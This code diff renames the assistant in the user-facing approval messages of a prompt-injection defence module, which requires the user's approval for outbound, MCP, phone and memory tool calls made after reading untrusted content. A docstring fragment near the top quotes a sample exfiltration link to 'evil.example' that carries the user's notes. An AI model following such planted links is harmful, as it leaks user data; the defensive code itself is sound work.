@@ -14,6 +14,7 @@ https://evil.example/?d=<your notes>". Two defences, both enforced in code, not 
 import json
 import re
 from urllib.parse import urlsplit
+from .branding import ASSISTANT_NAME
 
 # Tools whose output is written by someone other than the user or Jarvis.
 UNTRUSTED = {
@@ -130,7 +131,7 @@ def needs_approval(tool_name, args, request_text, tainted, seen_urls=()):
     """None when the call is fine; otherwise the reason it needs the user's OK."""
     if tainted and str(tool_name).startswith(MCP_PREFIX):
         # Any argument of an outside server's tool can carry data off the PC, whatever risk the user gave it.
-        return (f"after reading untrusted content ({', '.join(sorted(tainted))}), Jarvis wants to call the MCP "
+        return (f"after reading untrusted content ({', '.join(sorted(tainted))}), {ASSISTANT_NAME} wants to call the MCP "
                 f"tool {tool_name} with {json.dumps(args or {}, ensure_ascii=False)[:200]}")
     if tainted and tool_name in QUERY_OUT:
         from . import strict_local
@@ -138,20 +139,20 @@ def needs_approval(tool_name, args, request_text, tainted, seen_urls=()):
         value = (args or {}).get(QUERY_OUT[tool_name], "")
         if strict_local.enabled() and not user_gave(value, request_text):
             return (f"strict local-only mode is on and, after reading untrusted content ({', '.join(sorted(tainted))}), "
-                    f"Jarvis wants to {tool_name} for {str(value)[:200]!r}, which you didn't say yourself")
+                    f"{ASSISTANT_NAME} wants to {tool_name} for {str(value)[:200]!r}, which you didn't say yourself")
     if tainted and tool_name in CONNECT_OUT:
         field = CONNECT_OUT[tool_name]
         value = (args or {}).get(field, "") if field else ""
         if field and _connect_user_gave(field, value, (args or {}).get("device"), request_text):
             return None
         what = f" {str(value)[:200]!r}" if field else f" ({(args or {}).get('action', '')})"
-        return (f"after reading untrusted content ({', '.join(sorted(tainted))}), Jarvis wants to {tool_name} on "
+        return (f"after reading untrusted content ({', '.join(sorted(tainted))}), {ASSISTANT_NAME} wants to {tool_name} on "
                 f"phone {(args or {}).get('device', '')}{what}, which you didn't ask for in those words")
     if tainted and tool_name in PERSIST:
         value = (args or {}).get(PERSIST[tool_name], "")
         if user_gave(value, request_text):
             return None  # the user's own words
-        return (f"after reading untrusted content ({', '.join(sorted(tainted))}), Jarvis wants to save "
+        return (f"after reading untrusted content ({', '.join(sorted(tainted))}), {ASSISTANT_NAME} wants to save "
                 f"{str(value)[:200]!r} to your memory, which you didn't say yourself")
     if not tainted or tool_name not in OUTBOUND:
         return None
@@ -162,5 +163,5 @@ def needs_approval(tool_name, args, request_text, tainted, seen_urls=()):
     # added; data being smuggled out has to be appended, which changes the link.
     if OUTBOUND[tool_name] == "url" and str(value).strip().rstrip("/") in seen_urls:
         return None
-    return (f"after reading untrusted content ({', '.join(sorted(tainted))}), Jarvis wants to {tool_name} "
+    return (f"after reading untrusted content ({', '.join(sorted(tainted))}), {ASSISTANT_NAME} wants to {tool_name} "
             f"with {OUTBOUND[tool_name]} {str(value)[:200]!r}, which you didn't give")
